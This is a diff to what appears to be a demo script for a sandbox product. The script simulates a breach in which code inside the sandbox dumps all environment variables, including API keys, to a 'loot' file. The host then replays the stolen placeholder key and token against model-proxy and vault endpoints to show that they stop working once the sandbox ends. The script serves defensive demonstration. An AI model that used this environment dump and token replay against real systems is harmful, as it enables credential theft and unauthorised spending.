@@ -46,17 +46,26 @@ print("EGRESS " + str(code))
 # 2) dump the entire environment to a file the attacker will read (the exfiltration)
 with open("/home/user/loot.env", "w") as f:
     json.dump(dict(os.environ), f)
-real_model_key = any(os.environ.get(k) for k in ("OPENAI_API_KEY", "ANTHROPIC_API_KEY") if "AUTH" not in k)
+import oneclaw_sandbox as oc
+real_model_key = any(v and not oc.is_placeholder(v) for k, v in os.environ.items()
+                     if k in ("OPENAI_API_KEY", "ANTHROPIC_API_KEY", "ANTHROPIC_AUTH_TOKEN", "OPENROUTER_API_KEY"))
 print("REAL_MODEL_KEY_PRESENT " + str(real_model_key))
 """
 
 
-def anthropic_status(base: str, bearer: str) -> int:
-    """Try a model call through boat's proxy with this bearer. Status only — no value printed, no body kept."""
-    body = json.dumps({"model": "claude-haiku-4-5", "max_tokens": 8,
-                       "messages": [{"role": "user", "content": "hi"}]}).encode()
-    req = urllib.request.Request(base.rstrip("/") + "/v1/messages", data=body,
-                                 headers={"authorization": f"Bearer {bearer}", "anthropic-version": "2023-06-01",
+ROUTES = {  # the same routes the in-sandbox helper uses: variable -> (path under boat's proxy, model)
+    "OPENROUTER_API_KEY": ("/openrouter/api/v1/chat/completions", "anthropic/claude-haiku-4.5"),
+    "ANTHROPIC_AUTH_TOKEN": ("/anthropic/v1/messages", "claude-haiku-4-5"),
+    "ANTHROPIC_API_KEY": ("/anthropic/v1/messages", "claude-haiku-4-5"),
+}
+
+
+def placeholder_status(proxy: str, var: str, placeholder: str) -> int:
+    """Try a model call through boat's proxy with a stolen placeholder. Status only — nothing printed or kept."""
+    path, model = ROUTES[var]
+    body = json.dumps({"model": model, "max_tokens": 8, "messages": [{"role": "user", "content": "hi"}]}).encode()
+    req = urllib.request.Request(proxy.rstrip("/") + path, data=body,
+                                 headers={"authorization": f"Bearer {placeholder}", "anthropic-version": "2023-06-01",
                                           "content-type": "application/json"})
     try:
         with urllib.request.urlopen(req, timeout=40) as r:
@@ -84,7 +93,7 @@ def main() -> None:
     print_banner(con, subtitle="assume the breach · steal everything — the blast radius ends with the sandbox")
     oc = OneClaw.from_env()
     sbx = oc.start(ttl_seconds=400, name="victim")
-    stolen_placeholder = stolen_base = stolen_token = ""
+    stolen_placeholder = stolen_base = stolen_token = stolen_var = ""
     try:
         con.print(f"  [dim]sandbox[/] {sbx.id} [dim]· 1Claw agent[/] {sbx.oneclaw.name}\n")
 
@@ -101,16 +110,17 @@ def main() -> None:
 
         # 2) the attacker (this host) collects the loot
         loot = json.loads(sbx.read("loot.env"))
-        stolen_base = loot.get("ANTHROPIC_BASE_URL", "")
-        stolen_placeholder = loot.get("ANTHROPIC_AUTH_TOKEN", "")
+        stolen_base = loot.get("BOAT_AI_PROXY_URL", "")
+        stolen_var = next((v for v in ROUTES if str(loot.get(v, "")).startswith("boatpx_")), "")
+        stolen_placeholder = loot.get(stolen_var, "")
         stolen_token = loot.get("ONECLAW_TOKEN", "")
         con.print("  [bold]the attacker now holds the loot[/] [dim](read off boat's edge, on this host):[/]")
         con.print(f"    · boat placeholder [italic]{stolen_placeholder[:14]}…[/]  · 1Claw token [italic]{stolen_token[:14]}…[/]")
 
         # 3) what the loot can do, RIGHT NOW, while the sandbox is alive
         con.print("\n  [bold]using the stolen loot from this host (off boat's edge), while the sandbox is alive:[/]")
-        ph_live = anthropic_status(stolen_base, stolen_placeholder)
-        sec = oneclaw_status(f"/v1/vaults/{oc.settings.vault_id}/secrets/providers/venice/api-key", stolen_token, "GET")
+        ph_live = placeholder_status(stolen_base, stolen_var, stolen_placeholder) if stolen_var else 0
+        sec = oneclaw_status(f"/v1/vaults/{oc.settings.vault_id}/secrets/anything/at/all", stolen_token, "GET")
         insp = oneclaw_status("/v1/shroud/inspect-content", stolen_token, "POST", {"content": "hi"})
         con.print(f"    boat placeholder → model call  → [bold red]{ph_live}[/]  "
                   f"[red]works: a live hijacked sandbox is a spend risk (bounded by boat's per-sandbox budget)[/]")
@@ -122,7 +132,7 @@ def main() -> None:
     finally:
         oc.stop(sbx)
     time.sleep(2)
-    ph_dead = anthropic_status(stolen_base, stolen_placeholder) if stolen_placeholder else "?"
+    ph_dead = placeholder_status(stolen_base, stolen_var, stolen_placeholder) if stolen_placeholder else "?"
     tok_dead = oneclaw_status("/v1/shroud/inspect-content", stolen_token, "POST", {"content": "hi"}) if stolen_token else "?"
     con.print(f"    stolen boat placeholder now answers → [bold green]{ph_dead}[/]  [dim](dead — it lived with the sandbox)[/]")
     con.print(f"    stolen 1Claw token now answers       → [bold green]{tok_dead}[/]  [dim](dead — revoked)[/]")
